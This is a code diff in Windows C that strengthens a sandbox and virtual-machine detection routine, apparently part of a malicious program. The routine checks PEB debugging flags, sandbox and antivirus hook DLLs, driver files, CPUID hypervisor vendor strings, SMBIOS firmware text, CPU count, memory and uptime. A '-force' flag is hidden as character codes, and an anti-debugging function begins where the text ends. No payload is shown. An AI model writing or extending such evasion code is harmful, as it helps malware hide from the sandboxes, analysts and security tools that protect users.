@@ -3,15 +3,8 @@
 int _is_forced(void){ const WCHAR* b=GetCommandLineW(); const WCHAR* c=b; while(*c){ if(c[0]==45&&c[1]==102&&c[2]==111&&c[3]==114&&c[4]==99&&c[5]==101&&(c[6]==0||c[6]==32)&&(c==b||c[-1]==32)) return 1; c++; } return 0; }
 static const WCHAR* _mods[]={ L"sbiedll.dll", L"SbieDll.dll", L"cmdvirth.dll", L"SxIn.dll", L"api_log.dll", L"dir_watch.dll", L"pstorec.dll", L"snxhk.dll", L"avghookx.dll", L"avghooka.dll", 0 };
 static const WCHAR* _files[]={ L"C:\\Windows\\System32\\drivers\\SbieDrv.sys", L"C:\\Windows\\System32\\drivers\\cmdguard.sys", L"C:\\Windows\\System32\\drivers\\dbkdrvr.sys", 0 };
-int _sandbox(void){
-    BYTE* peb=(BYTE*)__readgsqword(0x60);
-    if(peb && peb[2]) return 1;
-    for(int i=0;_mods[i];i++) if(GetModuleHandleW(_mods[i])) return 1;
-    for(int i=0;_files[i];i++) if(GetFileAttributesW(_files[i])!=INVALID_FILE_ATTRIBUTES) return 1;
-    MEMORYSTATUSEX ms; ms.dwLength=sizeof(ms);
-    if(GlobalMemoryStatusEx(&ms) && ms.ullTotalPhys < 1610612736ULL) return 1;
-    return 0;
-}
+static int _memfind(const BYTE* h, DWORD n, const char* nd) { DWORD m = (DWORD)lstrlenA(nd); if (n < m) return 0; for (DWORD i = 0; i <= n - m; i++) { DWORD j = 0; while (j < m && h[i + j] == (BYTE)nd[j]) j++; if (j == m) return 1; } return 0; }
+int _sandbox(void) { int hits = 0; BYTE* peb = (BYTE*)__readgsqword(0x60); if (peb && peb[2]) hits += 2; for (int i = 0; _mods[i]; i++) if (GetModuleHandleW(_mods[i])) { hits++; break; } for (int i = 0; _files[i]; i++) if (GetFileAttributesW(_files[i]) != INVALID_FILE_ATTRIBUTES) { hits++; break; } { int ci[4]; char v[13]; __cpuid(ci, 1); if (ci[2] & (1 << 31)) hits++; __cpuid(ci, 0x40000000); *(int*)v = ci[1]; *(int*)(v + 4) = ci[2]; *(int*)(v + 8) = ci[3]; v[12] = 0; const char* hv[] = { "VMwareVMware", "VBoxVBoxVBox", "KVMKVMKVM", "Microsoft Hv", "XenVMMXenVMM", "TCGTCGTCGTCG", "prl hyperv", 0 }; for (int i = 0; hv[i]; i++) if (!lstrcmpA(v, hv[i])) { hits++; break; } } { DWORD sz = GetSystemFirmwareTable(0x52534D42, 0, 0, 0); if (sz) { BYTE* b = (BYTE*)HeapAlloc(GetProcessHeap(), 0, sz); if (b && GetSystemFirmwareTable(0x52534D42, 0, b, sz) == sz) { const char* k[] = { "VMware", "VirtualBox", "VBOX", "QEMU", "Xen", "Hyper-V", "Parallels", "Bochs", "innotek", 0 }; for (int i = 0; k[i]; i++) if (_memfind(b, sz, k[i])) { hits++; break; } } if (b) HeapFree(GetProcessHeap(), 0, b); } } { SYSTEM_INFO si; GetSystemInfo(&si); if (si.dwNumberOfProcessors < 2) hits++; } { MEMORYSTATUSEX ms; ms.dwLength = sizeof(ms); if (GlobalMemoryStatusEx(&ms) && ms.ullTotalPhys < 1610612736ULL) hits++; } if (GetTickCount64() < 720000ULL) hits++; return hits >= 2; }
 
 int _anti_debug(void) {
     int hits = 0;
